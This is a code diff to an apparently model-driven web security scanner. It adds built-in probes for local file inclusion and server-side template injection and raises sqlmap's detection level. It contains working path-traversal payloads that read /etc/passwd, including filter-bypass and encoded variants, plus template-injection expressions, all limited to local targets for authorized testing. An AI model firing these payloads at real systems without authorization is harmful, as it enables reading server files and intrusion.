@@ -21,7 +21,7 @@ import uuid
 from html.parser import HTMLParser
 from pathlib import Path
 from typing import Any
-from urllib.parse import unquote, urljoin, urlsplit
+from urllib.parse import parse_qsl, unquote, urlencode, urljoin, urlsplit, urlunsplit
 
 import requests
 
@@ -255,6 +255,14 @@ TOOL_CATEGORIES: dict[str, dict[str, Any]] = {
         "description": "Test a discovered parameterized local URL for command injection.",
         "tools": ["commix"],
     },
+    "exploit_confirm_lfi": {
+        "description": "Test a discovered parameterized local URL for local file inclusion / path traversal.",
+        "tools": ["lfi"],
+    },
+    "exploit_confirm_ssti": {
+        "description": "Test a discovered parameterized local URL for server-side template injection.",
+        "tools": ["ssti"],
+    },
 }
 
 # Explicit argument contracts. Qwen may select only arguments generated from
@@ -279,6 +287,8 @@ TOOL_ARGUMENT_SCHEMAS: dict[str, dict[str, Any]] = {
     "dalfox": {"required": ["url"], "optional": ["data"]},
     "xsstrike": {"required": ["url"], "optional": ["data"]},
     "commix": {"required": ["url", "param"], "optional": ["data"]},
+    "lfi": {"required": ["url", "param"], "optional": []},
+    "ssti": {"required": ["url", "param"], "optional": []},
 }
 
 TOOL_DESCRIPTIONS: dict[str, str] = {
@@ -300,6 +310,8 @@ TOOL_DESCRIPTIONS: dict[str, str] = {
     "dalfox": "Test an observed query-string URL for XSS candidates.",
     "xsstrike": "Test an observed query-string URL for XSS candidates.",
     "commix": "Test an observed HTTP query parameter for command injection.",
+    "lfi": "Test an observed HTTP query parameter for local file inclusion / path traversal (confirms on /etc/passwd content).",
+    "ssti": "Test an observed HTTP query parameter for server-side template injection (confirms on server-side expression evaluation).",
 }
 
 
@@ -574,6 +586,11 @@ def tool_availability() -> dict[str, tuple[bool, str]]:
         status["commix"] = (True, str(COMMIX_SCRIPT))
     else:
         status["commix"] = (False, f"Commix script not found: {COMMIX_SCRIPT}")
+
+    # Built-in probes implemented in pure Python (requests only, no external
+    # binary), so they are always available wherever the API itself runs.
+    status["lfi"] = (True, "built-in (requests-based /etc/passwd traversal probe)")
+    status["ssti"] = (True, "built-in (requests-based template-evaluation probe)")
 
     try:
         import requests as _requests  # noqa: F401
@@ -1386,14 +1403,20 @@ def _run_zap_scan(safe_url: str, context_name: str, context_id: str) -> list[dic
 # ----------------------- Exploit-confirmation tools ---------------------
 def run_sqlmap(url: str, param: str | None = None, data: str | None = None) -> list[dict[str, Any]]:
     safe_url = ensure_local_url(url)
-    # --level=3 (not the default 1) tests more injection points/techniques and
-    # adds cookie/header-based vectors; sqlmap's own CRITICAL message at level 1
-    # explicitly says to raise this if nothing is found. --risk stays at the
-    # default 1: risk controls potentially destructive techniques (heavier
-    # OR-based payloads that can alter data), which must stay conservative on
-    # any target, including a real authorized one — this raises thoroughness
-    # without raising danger.
-    cmd = ["sqlmap", "-u", safe_url, "--batch", "--risk=1", "--level=3"]
+    # --level=5 is sqlmap's MAXIMUM detection level (1-5): on top of the default
+    # GET/POST points it also tests the Cookie header, the User-Agent/Referer, the
+    # Host header, and every other HTTP header, and widens the payload boundaries
+    # tried per point. This surfaces more genuinely-injectable vectors (the goal:
+    # more real High/Critical confirmations), and sqlmap's own CRITICAL message at
+    # lower levels explicitly tells you to raise it when nothing is found.
+    # --risk stays at the default 1 on purpose: --level controls WHERE sqlmap
+    # looks (safe to maximise), while --risk controls HOW destructive the payloads
+    # are (heavier OR-based tests that can alter data) and must stay conservative
+    # on any target, including a real authorized one. So this raises thoroughness
+    # without raising danger. Trade-off: level 5 tests far more per parameter, so
+    # a single probe can take noticeably longer (and may hit the timeout below);
+    # dial back to 4 if full scans get too slow.
+    cmd = ["sqlmap", "-u", safe_url, "--batch", "--risk=1", "--level=5"]
     if param:
         cmd.extend(["-p", param])
     if data:
@@ -1577,6 +1600,141 @@ def run_commix(url: str, param: str | None = None, data: str | None = None) -> l
     return [_record("commix", kind="finding" if detected else "tool_output", name="Command injection candidate" if detected else "Commix execution output", severity="Critical" if detected else "Unclassified", confidence="Tool-indicated; human reproduction required", url=safe_url, method="POST" if data else "GET", parameter=param, evidence=output[-4000:], root_cause="Input may influence an operating-system command." if detected else None, remediation="Avoid shell invocation with user input; use fixed executable/argument arrays and strict allow-lists." if detected else None, verified=False, raw_output=output)]
 
 
+def _with_param_value(url: str, param: str, value: str) -> str:
+    """Return `url` with query parameter `param` set to `value`, preserving the
+    other parameters. Used by the built-in LFI/SSTI probes to inject a single
+    payload into one observed parameter without disturbing the rest of the query.
+    """
+    parts = urlsplit(url)
+    pairs = parse_qsl(parts.query, keep_blank_values=True)
+    new_pairs = [(k, value if k == param else v) for k, v in pairs]
+    if param not in [k for k, _ in pairs]:
+        new_pairs.append((param, value))
+    return urlunsplit(parts._replace(query=urlencode(new_pairs)))
+
+
+# Built-in path-traversal payloads: climb enough levels to reach the filesystem
+# root from any plausible app directory, then read /etc/passwd. Plain, encoded,
+# and a dot/slash-filter bypass variant are all tried; confirmation keys ONLY on
+# the literal first-line content of /etc/passwd, which no benign response emits.
+_LFI_PAYLOADS = (
+    "../../../../../../../../etc/passwd",
+    "../../../../../../../../etc/passwd%00",
+    "....//....//....//....//....//....//etc/passwd",
+    "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    "/etc/passwd",
+)
+_LFI_MARKER = "root:x:0:0:"
+
+
+def run_lfi(url: str, param: str) -> list[dict[str, Any]]:
+    """Confirm local file inclusion / path traversal on one observed parameter.
+
+    Injects traversal payloads targeting /etc/passwd into `param` and confirms
+    ONLY on the unambiguous marker ``root:x:0:0:`` (the literal first line of
+    /etc/passwd). No external binary: a small requests-based probe. Reading an
+    arbitrary server file is High severity (information disclosure that commonly
+    leads to credential/source exposure); verified stays False pending human
+    reproduction.
+    """
+    safe_url = ensure_local_url(url)
+    attempts: list[str] = []
+    detected = False
+    hit_payload = None
+    snippet = ""
+    for payload in _LFI_PAYLOADS:
+        probe = _with_param_value(safe_url, param, payload)
+        attempts.append(probe)
+        try:
+            resp = requests.get(probe, timeout=REQUEST_TIMEOUT, headers=_auth_header_dict(), allow_redirects=True)
+        except requests.RequestException as exc:
+            attempts.append(f"  -> request error: {type(exc).__name__}: {exc}")
+            continue
+        body = resp.text or ""
+        if _LFI_MARKER in body:
+            detected = True
+            hit_payload = payload
+            idx = body.find(_LFI_MARKER)
+            snippet = body[max(0, idx - 40): idx + 400]
+            break
+    output = "Tested payloads:\n" + "\n".join(attempts)
+    if detected:
+        output += f"\n\nCONFIRMED: '{_LFI_MARKER}' returned for payload {hit_payload!r}\n--- leaked content ---\n{snippet}"
+    return [_record(
+        "lfi",
+        kind="finding" if detected else "tool_output",
+        name="Local file inclusion candidate" if detected else "LFI probe output",
+        severity="High" if detected else "Unclassified",
+        confidence="Tool-confirmed (/etc/passwd content returned); human reproduction required" if detected else "No traversal marker returned",
+        url=safe_url, method="GET", parameter=param,
+        evidence=(snippet or output)[:4000],
+        root_cause="A request parameter is used to build a filesystem path without containment, allowing path traversal." if detected else None,
+        remediation="Resolve the requested path and reject anything outside an allow-listed base directory; never pass user input to file APIs directly." if detected else None,
+        verified=False, raw_output=output[-6000:],
+    )]
+
+
+# SSTI probes: each payload evaluates to a value that (a) cannot plausibly occur
+# by chance and (b) is NOT the literal payload text, so a match proves the engine
+# EVALUATED the expression rather than merely reflecting it. 1234*5678=7006652
+# covers Jinja2/Twig ({{...}}) and Freemarker/Velocity/Spring-EL (${...}); the
+# string-repetition {{7*'7'}}=7777777 is a Jinja/Twig-specific confirmation.
+_SSTI_PROBES = (
+    ("{{1234*5678}}", "7006652"),
+    ("${1234*5678}", "7006652"),
+    ("#{1234*5678}", "7006652"),
+    ("{{7*'7'}}", "7777777"),
+    ("<%= 1234*5678 %>", "7006652"),
+)
+
+
+def run_ssti(url: str, param: str) -> list[dict[str, Any]]:
+    """Confirm server-side template injection on one observed parameter.
+
+    Injects an arithmetic marker into `param` and confirms ONLY when the computed
+    result appears in the response AND the literal payload does NOT — that pair
+    proves server-side evaluation, not harmless reflection. No external binary.
+    Template injection is an RCE-class issue -> Critical on confirmation; verified
+    stays False pending human reproduction.
+    """
+    safe_url = ensure_local_url(url)
+    attempts: list[str] = []
+    detected = False
+    hit = None
+    snippet = ""
+    for payload, expected in _SSTI_PROBES:
+        probe = _with_param_value(safe_url, param, payload)
+        attempts.append(f"{payload} -> expect {expected}")
+        try:
+            resp = requests.get(probe, timeout=REQUEST_TIMEOUT, headers=_auth_header_dict(), allow_redirects=True)
+        except requests.RequestException as exc:
+            attempts.append(f"  -> request error: {type(exc).__name__}: {exc}")
+            continue
+        body = resp.text or ""
+        # Evaluated (expected present) AND not merely reflected (literal absent).
+        if expected in body and payload not in body:
+            detected = True
+            hit = (payload, expected)
+            idx = body.find(expected)
+            snippet = body[max(0, idx - 60): idx + 200]
+            break
+    output = "Tested probes:\n" + "\n".join(attempts)
+    if detected:
+        output += f"\n\nCONFIRMED: payload {hit[0]!r} evaluated to {hit[1]!r} (not reflected literally)\n--- context ---\n{snippet}"
+    return [_record(
+        "ssti",
+        kind="finding" if detected else "tool_output",
+        name="Server-side template injection candidate" if detected else "SSTI probe output",
+        severity="Critical" if detected else "Unclassified",
+        confidence="Tool-confirmed (expression evaluated server-side); human reproduction required" if detected else "No payload evaluated",
+        url=safe_url, method="GET", parameter=param,
+        evidence=(snippet or output)[:4000],
+        root_cause="User input is rendered inside a server-side template and evaluated as code." if detected else None,
+        remediation="Never build templates from user input; pass user data only as sandboxed template variables, and use a logic-less/sandboxed engine." if detected else None,
+        verified=False, raw_output=output[-6000:],
+    )]
+
+
 TOOL_FUNCTIONS = {
     "subfinder": run_subfinder,
     "amass": run_amass,
@@ -1596,6 +1754,8 @@ TOOL_FUNCTIONS = {
     "dalfox": run_dalfox,
     "xsstrike": run_xsstrike,
     "commix": run_commix,
+    "lfi": run_lfi,
+    "ssti": run_ssti,
 }
 
 
